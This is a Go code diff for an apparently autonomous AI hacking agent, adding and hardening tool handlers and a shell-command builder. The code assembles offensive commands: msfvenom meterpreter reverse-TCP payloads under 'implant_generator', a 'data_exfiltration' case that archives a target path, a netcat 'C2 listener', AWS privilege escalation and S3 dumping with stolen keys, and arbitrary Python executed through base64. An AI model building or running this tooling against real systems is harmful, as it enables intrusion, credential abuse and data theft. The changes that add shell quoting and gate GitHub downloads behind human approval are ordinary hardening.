@@ -2534,9 +2821,17 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 		if repo == "" {
 			return "[Error] repo is required"
 		}
-		// Gate through HitL
-		suspendMsg := core.GlobalHitL.RequestApproval()
-		return fmt.Sprintf("%s | GitHub download: '%s' | File: '%s' | Reason: %s", suspendMsg, repo, filePattern, reason)
+		// First pass suspends for approval; the orchestrator re-executes with an
+		// approval token once the operator accepts.
+		if !core.ApprovalGranted(ctx) {
+			suspendMsg := core.GlobalHitL.RequestApproval()
+			return fmt.Sprintf("%s | GitHub download: '%s' | File: '%s' | Reason: %s", suspendMsg, repo, filePattern, reason)
+		}
+		out, err := toolmgr.DownloadFromGitHub(ctx, repo, filePattern, r.sandbox)
+		if err != nil {
+			return fmt.Sprintf("[GitHub Download Error] %v", err)
+		}
+		return out
 	}
 
 	// ── EXPLOITATION BUILTINS ──────────────────────────────────────────────
@@ -2648,7 +2943,7 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 	r.builtins["analyze_source_code"] = func(ctx context.Context, args map[string]any) string {
 		path, _ := args["file_path"].(string)
 		// Try to syntax highlight and number lines for better LLM context
-		cmd := fmt.Sprintf("cat -n '%s' | head -n 500", path)
+		cmd := fmt.Sprintf("cat -n %s | head -n 500", shellutil.Quote(path))
 		out, err := r.sandbox.Execute(ctx, cmd)
 		if err != nil {
 			return fmt.Sprintf("[Source Analysis Error] Failed to read %s: %v", path, err)
@@ -2715,7 +3010,8 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 	}
 	r.builtins["aws_escalate_privs"] = func(ctx context.Context, args map[string]any) string {
 		accessKey, _ := args["access_key"].(string)
-		out, err := cloud.AWSEscalatePrivs(ctx, accessKey, r.sandbox)
+		secretKey, _ := args["secret_key"].(string)
+		out, err := cloud.AWSEscalatePrivs(ctx, accessKey, secretKey, r.sandbox)
 		if err != nil {
 			return fmt.Sprintf("[AWS Error] %v", err)
 		}
@@ -2723,7 +3019,8 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 	}
 	r.builtins["aws_dump_s3"] = func(ctx context.Context, args map[string]any) string {
 		accessKey, _ := args["access_key"].(string)
-		out, err := cloud.AWSDumpS3(ctx, accessKey, r.sandbox)
+		secretKey, _ := args["secret_key"].(string)
+		out, err := cloud.AWSDumpS3(ctx, accessKey, secretKey, r.sandbox)
 		if err != nil {
 			return fmt.Sprintf("[AWS Error] %v", err)
 		}
@@ -2794,7 +3091,7 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 			Args:    map[string]any{"target": target, "agent_type": agentType},
 		}
 
-		res := r.subagents.SpawnSubagent(ctx, task, nil)
+		res := r.subagents.SpawnSubagent(ctx, task, r.Emit)
 		if res.Error != nil {
 			return fmt.Sprintf("[SUBAGENT FAILURE — %s]\nError: %v\nPartial Output:\n%s", name, res.Error, res.Output)
 		}
@@ -2808,7 +3105,7 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 				if r.subagents == nil {
 					r.subagents = NewSubagentManager(r.provider, r, 5)
 				}
-				results := r.subagents.ExecuteParallel(ctx, tasks, nil)
+				results := r.subagents.ExecuteParallel(ctx, tasks, r.Emit)
 				return FormatResultsForLLM(results)
 			}
 			return "[Error] tasks list or target parameter required"
@@ -2863,7 +3160,7 @@ OUTPUT ONLY THE SOURCE CODE. NO EXPLANATIONS. NO MARKDOWN.`, command)
 			r.subagents = NewSubagentManager(r.provider, r, 5)
 		}
 
-		results := r.subagents.ExecuteParallel(ctx, tasks, nil)
+		results := r.subagents.ExecuteParallel(ctx, tasks, r.Emit)
 		return FormatResultsForLLM(results)
 	}
 }
@@ -2897,13 +3194,13 @@ func buildSkillCommand(name string, args map[string]any) string {
 		if wordlist == "" {
 			wordlist = "/usr/share/wordlists/dirb/common.txt"
 		}
-		return fmt.Sprintf("ffuf -u '%s' -w %s -mc 200,301,302,403 -s", url, wordlist)
+		return fmt.Sprintf("ffuf -u %s -w %s -mc 200,301,302,403 -s", shellutil.Quote(url), shellutil.Quote(wordlist))
 	case "python_execute", "python_execute_tool":
 		script, _ := args["script"].(string)
 		scriptArgs, _ := args["args"].(string)
 		if script != "" {
 			b64 := base64.StdEncoding.EncodeToString([]byte(script))
-			return fmt.Sprintf("python3 -c \"import base64; exec(base64.b64decode('%s').decode('utf-8'))\" %s", b64, scriptArgs)
+			return fmt.Sprintf("python3 -c \"import base64; exec(base64.b64decode('%s').decode('utf-8'))\" %s", b64, shellutil.Quote(scriptArgs))
 		}
 		return "python3 --version"
 	case "web_browse", "http_request":
@@ -2937,7 +3234,7 @@ func buildSkillCommand(name string, args map[string]any) string {
 			if !strings.Contains(target, "FUZZ") {
 				target = strings.TrimRight(target, "/") + "/FUZZ"
 			}
-			return fmt.Sprintf("ffuf -u '%s' -w /usr/share/wordlists/dirb/common.txt -mc 200,301,302,403 -s", target)
+			return fmt.Sprintf("ffuf -u %s -w /usr/share/wordlists/dirb/common.txt -mc 200,301,302,403 -s", shellutil.Quote(target))
 		}
 		return "which ffuf || echo '[Fuzzer Ready]'"
 	case "osint_recon_workflow", "deep_web_enum":
@@ -2946,7 +3243,7 @@ func buildSkillCommand(name string, args map[string]any) string {
 			target, _ = args["target"].(string)
 		}
 		if target != "" {
-			return fmt.Sprintf("subfinder -d '%s' -silent || whois '%s'", target, target)
+			return fmt.Sprintf("subfinder -d %s -silent || whois %s", shellutil.Quote(target), shellutil.Quote(target))
 		}
 		return "subfinder -version || whois --version"
 	case "dynamic_payload_compiler", "implant_generator":
@@ -2962,14 +3259,14 @@ func buildSkillCommand(name string, args map[string]any) string {
 		if lport == "" {
 			lport = "4444"
 		}
-		return fmt.Sprintf("msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=%s LPORT=%s -f %s 2>/dev/null || echo '[Payload compiler target: %s:%s format %s]'", lhost, lport, format, lhost, lport, format)
+		return fmt.Sprintf("msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=%s LPORT=%s -f %s", shellutil.Quote(lhost), shellutil.Quote(lport), shellutil.Quote(format))
 	case "smart_data_exfiltration", "data_exfiltration":
 		path, _ := args["path"].(string)
 		if path == "" {
 			path, _ = args["source_path"].(string)
 		}
 		if path != "" {
-			return fmt.Sprintf("ls -la '%s' && tar -czf /tmp/exfil.tar.gz '%s' 2>/dev/null || true", path, path)
+			return fmt.Sprintf("ls -la %s && tar -czf /tmp/exfil.tar.gz %s", shellutil.Quote(path), shellutil.Quote(path))
 		}
 		return "tar --version"
 	case "c2_listener_orchestrator":
@@ -2977,11 +3274,11 @@ func buildSkillCommand(name string, args map[string]any) string {
 		if port == "" {
 			port = "4444"
 		}
-		return fmt.Sprintf("nc -lvnp %s 2>&1 || echo '[C2 listener port %s active]'", port, port)
+		return fmt.Sprintf("nc -lvnp %s", shellutil.Quote(port))
 	case "pwn_tools", "binary_exploitation":
 		binary, _ := args["binary"].(string)
 		if binary != "" {
-			return fmt.Sprintf("checksec --file='%s' || file '%s'", binary, binary)
+			return fmt.Sprintf("checksec --file=%s || file %s", shellutil.Quote(binary), shellutil.Quote(binary))
 		}
 		return "checksec --version || file --version"
 	default:
@@ -2996,10 +3293,10 @@ func buildSkillCommand(name string, args map[string]any) string {
 
 		// 2. Specific file read fallback
 		if path, ok := args["file_path"].(string); ok && strings.TrimSpace(path) != "" {
-			return fmt.Sprintf("cat -n '%s' 2>/dev/null || head -n 200 '%s'", path, path)
+			return fmt.Sprintf("cat -n %s 2>/dev/null || head -n 200 %s", shellutil.Quote(path), shellutil.Quote(path))
 		}
 		if path, ok := args["path"].(string); ok && strings.TrimSpace(path) != "" {
-			return fmt.Sprintf("cat -n '%s' 2>/dev/null || head -n 200 '%s'", path, path)
+			return fmt.Sprintf("cat -n %s 2>/dev/null || head -n 200 %s", shellutil.Quote(path), shellutil.Quote(path))
 		}
 
 		// 3. Target parameter probes
@@ -3021,15 +3318,15 @@ func buildSkillCommand(name string, args map[string]any) string {
 				continue
 			}
 			if s, ok := v.(string); ok && strings.TrimSpace(s) != "" {
-				parts = append(parts, fmt.Sprintf("--%s '%s'", k, shellQuote(s)))
+				parts = append(parts, fmt.Sprintf("--%s %s", k, shellutil.Quote(s)))
 			}
 		}
 		if target != "" {
-			parts = append(parts, fmt.Sprintf("'%s'", shellQuote(target)))
+			parts = append(parts, shellutil.Quote(target))
 		}
 
 		cmd := strings.Join(parts, " ")
-		return fmt.Sprintf("which %s >/dev/null 2>&1 && %s || searchsploit '%s' 2>/dev/null || %s", binName, cmd, name, cmd)
+		return fmt.Sprintf("which %s >/dev/null 2>&1 && %s || searchsploit %s 2>/dev/null || %s", shellutil.Quote(binName), cmd, shellutil.Quote(name), cmd)
 	}
 }
 
@@ -3223,10 +3520,6 @@ func buildMemoryEdges(id, label string, props map[string]any, sourceID, targetID
 	}
 
 	return edges
-}
-
-func shellQuote(s string) string {
-	return strings.ReplaceAll(s, "'", "'\\''")
 }
 
 func firstStringProp(props map[string]any, keys ...string) string {
